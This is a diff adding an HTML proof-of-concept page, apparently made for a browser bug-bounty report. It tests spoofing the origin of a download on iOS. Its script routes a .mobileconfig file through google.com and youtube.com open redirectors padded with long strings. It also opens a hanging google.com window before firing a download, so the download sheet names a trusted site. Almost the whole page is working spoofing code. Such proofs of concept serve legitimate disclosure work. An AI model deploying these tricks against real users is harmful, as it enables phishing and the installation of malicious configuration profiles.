@@ -1,0 +1,80 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>Download Origin Spoof via Long URL</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<style>
+body{margin:0;font-family:-apple-system,BlinkMacSystemFont,system-ui;background:#f5f5f7;color:#111;text-align:center}
+h2{margin-top:40px} .grp{max-width:480px;margin:16px auto;background:#fff;padding:16px;border-radius:16px;box-shadow:0 10px 40px rgba(0,0,0,.12);text-align:left}
+button,a.btn{display:block;font-size:14px;padding:11px 14px;border-radius:10px;border:none;background:#007aff;color:#fff;margin:6px 0;cursor:pointer;text-decoration:none;text-align:center}
+small{color:#666;font-size:12px} code{font-size:11px;word-break:break-all;color:#0a62d0}
+#log{white-space:pre-wrap;word-break:break-all;font-family:monospace;font-size:12px;background:#111;color:#8be9fd;padding:10px;border-radius:8px;text-align:left;margin:14px}
+</style>
+</head>
+<body>
+<h2>Download Origin Spoof &mdash; Long URL</h2>
+<p>Combine the long-URL trick with the download dialog so iOS attributes the download to a truncated <b>google.com&hellip;</b> instead of this site.</p>
+
+<div class="grp">
+<h3>D1. Google redirect, padded long</h3>
+<small>Download routed through <code>google.com/url?q=&lt;file&gt;</code> plus long padding. Does the download sheet say it's from google.com?</small>
+<button onclick="d1()">D1: download via long google.com/url</button>
+</div>
+
+<div class="grp">
+<h3>D2. window.open long google.com then file</h3>
+<small>Opens a long google.com URL (hanging), then triggers the file download from the opener while that origin is on screen.</small>
+<button onclick="d2()">D2: window.open long google.com + download</button>
+</div>
+
+<div class="grp">
+<h3>D3. Long path on trusted-leading redirector</h3>
+<small>YouTube redirect (confirmed earlier) but with a long padded target.</small>
+<a class="btn" id="d3">D3: youtube redirect (long)</a>
+</div>
+
+<div class="grp">
+<h3>D4. Control: direct download (this origin)</h3>
+<button onclick="d4()">D4: direct download (shows real origin)</button>
+</div>
+
+<div id="log"></div>
+
+<script>
+var L=document.getElementById('log'); function l(m){L.textContent+=m+'\n';}
+var FILE='https://artha231.github.io/chrome-vrp-poc/test.mobileconfig';
+var PADQ = '&'+'pad='.repeat(1)+'a'.repeat(1600);  // long padding to force truncation
+
+// D1: google.com/url redirector, long
+function d1(){
+  var u='https://www.google.com/url?q='+encodeURIComponent(FILE)+PADQ;
+  l('D1 -> '+u.slice(0,80)+'...('+u.length+' chars)');
+  location.href=u;
+}
+
+// D2: open long hanging google.com, then download from opener
+function d2(){
+  var longG='https://google.com:8080/'+'download/'.repeat(30)+'a'.repeat(1500);
+  l('D2 open long google.com hang then download');
+  var w=window.open(longG,'_blank');
+  setTimeout(function(){
+    var a=document.createElement('a'); a.href=FILE; a.download='';
+    document.body.appendChild(a); a.click(); a.remove();
+    l('D2 download triggered from opener');
+  }, 250);
+}
+
+// D3: youtube redirect with long padded target
+document.getElementById('d3').href =
+  'https://www.youtube.com/redirect?q='+encodeURIComponent(FILE)+'&'+'a'.repeat(1600);
+
+// D4: control
+function d4(){
+  l('D4 direct download');
+  var a=document.createElement('a'); a.href=FILE; a.download='';
+  document.body.appendChild(a); a.click(); a.remove();
+}
+</script>
+</body>
+</html>
